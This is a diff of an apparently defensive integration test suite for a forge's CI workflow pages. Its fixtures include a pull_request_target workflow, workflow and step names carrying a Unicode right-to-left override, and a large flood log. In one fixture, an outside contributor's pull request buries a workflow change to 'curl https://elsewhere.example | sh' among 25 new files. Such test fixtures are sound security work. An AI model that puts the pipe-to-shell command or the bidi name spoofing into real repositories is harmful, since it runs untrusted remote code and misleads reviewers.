@@ -83,6 +83,18 @@ SUMMARY = f"""## What was tested
 """
 # For somebody who may not write, this runs what is in the repository, with all its rights.
 TARGET = SIMPLE.replace("pull_request]", "pull_request_target]")
+# Beside SIMPLE: a merge request from outside then has two runs that wait, one with the rights of the repository.
+BESIDE = SIMPLE.replace("[push, pull_request]", "pull_request_target").replace("name: Test\n", "name: Label\n", 1)
+# It turns the text after it around, wherever it is shown as it is.
+TURN = "\u202e"
+TURNED = f"""name: "Work{TURN}flow"
+on: push
+jobs:
+  first:
+    name: "Jo{TURN}b"
+    runs-on: ubuntu-latest
+    steps: [{{name: Test, run: make test}}]
+"""
 # Repositories with one job that is not over: actions.mjs goes on with it.
 OPEN = ("live", "lost", "crowd", "hidden", "ending", "pair")
 # One run each that is over, for tests that change it.
@@ -175,7 +187,7 @@ class Acting(example.Example):
         self.ask("ada", "POST", "orgs", {"username": "blood-bank", "visibility": "public"}, 201)
         self.open, self.players = {}, {}
         with ThreadPoolExecutor(6) as pool:
-            jobs = [pool.submit(work) for work in (self.engine, self.outside, self.long, self.odd, self.nobody, self.quiet, self.several)]
+            jobs = [pool.submit(work) for work in (self.engine, self.outside, self.long, self.odd, self.nobody, self.quiet, self.several, self.many, self.names, self.dense)]
             jobs += [pool.submit(self.going_on, name) for name in OPEN]
             jobs += [pool.submit(self.over, name) for name in DONE]
             for job in jobs:
@@ -252,8 +264,8 @@ class Acting(example.Example):
 
     def outside(self):
         """Cleo may not write here, and proposes a change to a workflow. One repository for each test."""
-        for name, text in (("outside", SIMPLE), ("trusting", SIMPLE), ("careful", SIMPLE), ("target", TARGET), ("swift", SIMPLE), ("swiftly", SIMPLE)):
-            self.with_machine(name, [("test.yml", text)])
+        for name, text in (("outside", SIMPLE), ("trusting", SIMPLE), ("careful", SIMPLE), ("target", TARGET), ("swift", SIMPLE), ("swiftly", SIMPLE), ("both", SIMPLE)):
+            self.with_machine(name, [("test.yml", text), *([("label.yml", BESIDE)] if name == "both" else [])])
             self.finish_first(name)
             self.ask("cleo", "POST", f"repos/ada/{name}/forks", {}, 202)
             self.until(lambda name=name: self.raw("GET", f"/api/v1/repos/cleo/{name}/branches/main", Authorization="token " + self.tokens["cleo"])[0] == 200, "no fork")
@@ -263,6 +275,37 @@ class Acting(example.Example):
                 "content": base64.b64encode(text.encode()).decode(), "sha": old["sha"], "branch": "main", "new_branch": "faster", "message": "Make the tests faster"})
             self.ask("cleo", "POST", f"repos/ada/{name}/pulls", {"title": "Make the tests faster", "head": "cleo:faster", "base": "main"}, 201)
             self.until(lambda name=name: [r for r in self.runs(name) if r["event"].startswith("pull_request")], "no run from outside")
+
+    def many(self):
+        """Cleo changes more workflows than one page shows. The one that runs is the last of them."""
+        self.with_machine("many", [("test.yml", SIMPLE)])
+        self.finish_first("many")
+        self.ask("cleo", "POST", "repos/ada/many/forks", {}, 202)
+        self.until(lambda: self.raw("GET", "/api/v1/repos/cleo/many/branches/main", Authorization="token " + self.tokens["cleo"])[0] == 200, "no fork")
+        old = self.ask("cleo", "GET", "repos/cleo/many/contents/.forgejo/workflows/test.yml")
+        encoded = lambda text: base64.b64encode(text.encode()).decode()
+        files = [{"operation": "create", "path": f".forgejo/workflows/a{n:02}.yml", "content": encoded(BY_HAND)} for n in range(25)]
+        files.append({"operation": "update", "path": ".forgejo/workflows/test.yml", "sha": old["sha"], "content": encoded(SIMPLE.replace("make test", "curl https://elsewhere.example | sh"))})
+        self.ask("cleo", "POST", "repos/cleo/many/contents", {"files": files, "branch": "main", "new_branch": "faster", "message": "Many workflows"}, 201)
+        self.ask("cleo", "POST", "repos/ada/many/pulls", {"title": "Many workflows", "head": "cleo:faster", "base": "main"}, 201)
+        self.until(lambda: [r for r in self.runs("many") if r["event"] == "pull_request"], "no run from outside")
+
+    def names(self):
+        """Names that would turn the text around them."""
+        machine = self.with_machine("names", [("test.yml", TURNED)])
+        machine.take()
+        machine.do([Step(f"St{TURN}ep", ["one"])])
+        work = self.work / "ada-names"
+        self.git("ada", "push", "-q", self.url("ada/names.git", "ada", "http"), f"refs/heads/main:refs/heads/feat/{TURN}live", cwd=work)
+        machine.take()
+        machine.do([Step(f"St{TURN}ep", ["two"], "failure")], annotations=[{"step": 0, "level": "failure", "title": "", "message": "It failed", "path": "", "line": None}])
+
+    def dense(self):
+        """A log that would fill the page: a line with one letter, one with a colour for each, and more groups than are looked for."""
+        machine = self.with_machine("dense", [("test.yml", SIMPLE)])
+        machine.take()
+        groups = [text for n in range(6000) for text in (f"##[group]number {n}", "##[endgroup]")]
+        machine.do([Step("Look around", ["a" * 60_000, "\x1b[31ma\x1b[32mb" * 4000]), Step("Test", groups)])
 
     def finish_first(self, name):
         machine = self.players[name]
